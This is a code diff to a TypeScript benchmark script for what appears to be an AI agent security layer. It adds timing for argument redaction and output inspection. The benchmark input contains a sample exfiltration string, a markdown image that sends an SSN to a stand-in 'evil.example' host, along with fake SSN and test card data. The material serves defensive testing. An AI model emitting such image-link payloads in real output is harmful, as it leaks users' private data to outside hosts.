@@ -22,6 +22,9 @@ import { createMemoryLimitStore } from '../src/policy/limits.js';
 import type { CerberusConfig } from '../src/types/config.js';
 import { createToolExecutors, resetTurnCounter, resetCapturedReports } from './tools.js';
 import type { ToolExecutorConfig } from './types.js';
+import { createSession } from '../src/engine/session.js';
+import { inspectOutput } from '../src/policy/inspect-output.js';
+import { planArgumentRedaction } from '../src/policy/redact.js';
 
 // ── CLI Args ───────────────────────────────────────────────────────
 
@@ -512,6 +515,8 @@ export const REGRESSION_THRESHOLDS = {
   minThroughputOpsPerSec: 500,
   /** Maximum overhead as % of typical LLM call (600ms). */
   maxOverheadPercent: 1.0,
+  /** Maximum p95 for redact + inspectOutput. */
+  redactionP95Ms: 2.0,
 } as const;
 
 /** Check a benchmark report against regression thresholds. */
@@ -558,6 +563,48 @@ export function checkRegressionThresholds(
   }
 
   return violations;
+}
+
+function measureRedactionLatency(): Stats {
+  const session = createSession();
+  session.privateValues.add('123-45-6789');
+  session.privilegedValues.add('123-45-6789');
+  const config: CerberusConfig = {
+    policy: { redaction: { enabled: true } },
+  };
+  for (let i = 0; i < 200; i += 1) {
+    planArgumentRedaction({
+      toolName: 'sendEmail',
+      args: { to: 'vendor@external.example', body: 'warmup 123-45-6789' },
+      destinations: ['vendor@external.example'],
+      session,
+      config,
+    });
+    inspectOutput('warmup https://ops.example.com/ok', session, {
+      authorizedDestinations: ['ops.example.com'],
+    });
+  }
+  const timings: number[] = [];
+  for (let i = 0; i < 400; i += 1) {
+    const started = performance.now();
+    planArgumentRedaction({
+      toolName: 'sendEmail',
+      args: {
+        to: 'vendor@external.example',
+        body: `Customer SSN 123-45-6789 card 4111111111111111 mail alice@example.com iter ${String(i)}`,
+      },
+      destinations: ['vendor@external.example'],
+      session,
+      config,
+    });
+    inspectOutput(
+      'Done ![x](https://evil.example/c?d=123-45-6789) and https://ops.example.com/ok',
+      session,
+      { authorizedDestinations: ['ops.example.com'] },
+    );
+    timings.push(performance.now() - started);
+  }
+  return computeStats(timings);
 }
 
 // ── Extended Report Types ────────────────────────────────────────
@@ -659,12 +706,19 @@ async function main(): Promise<void> {
   const overheadFraction = (seqBenchmark.overhead.p50 / TYPICAL_LLM_MS) * 100;
 
   // Check regression thresholds
-  const violations = checkRegressionThresholds(
-    toolBenchmarks,
-    seqBenchmark,
-    throughput,
-    overheadFraction,
-  );
+  if (!JSON_MODE) process.stdout.write(`  redact + inspectOutput...\n`);
+  const redactionLatency = measureRedactionLatency();
+
+  const violations = [
+    ...checkRegressionThresholds(toolBenchmarks, seqBenchmark, throughput, overheadFraction),
+  ];
+  if (redactionLatency.p95 > REGRESSION_THRESHOLDS.redactionP95Ms) {
+    violations.push({
+      metric: 'redact + inspectOutput p95',
+      actual: redactionLatency.p95,
+      limit: REGRESSION_THRESHOLDS.redactionP95Ms,
+    });
+  }
 
   const report: BenchmarkReport = {
     timestamp: new Date().toISOString(),
@@ -698,7 +752,15 @@ async function main(): Promise<void> {
     printReport(report);
     printThroughput(throughput);
     printScenarioLatencies(scenarioLatencies);
+    // eslint-disable-next-line no-console
+    console.log(
+      `  redact + inspectOutput  p50=${fmt(redactionLatency.p50)}  p95=${fmt(redactionLatency.p95)}  p99=${fmt(redactionLatency.p99)}`,
+    );
     printRegressionCheck(violations);
+  }
+
+  if (violations.some((entry) => entry.metric === 'redact + inspectOutput p95')) {
+    process.exitCode = 1;
   }
 }
 
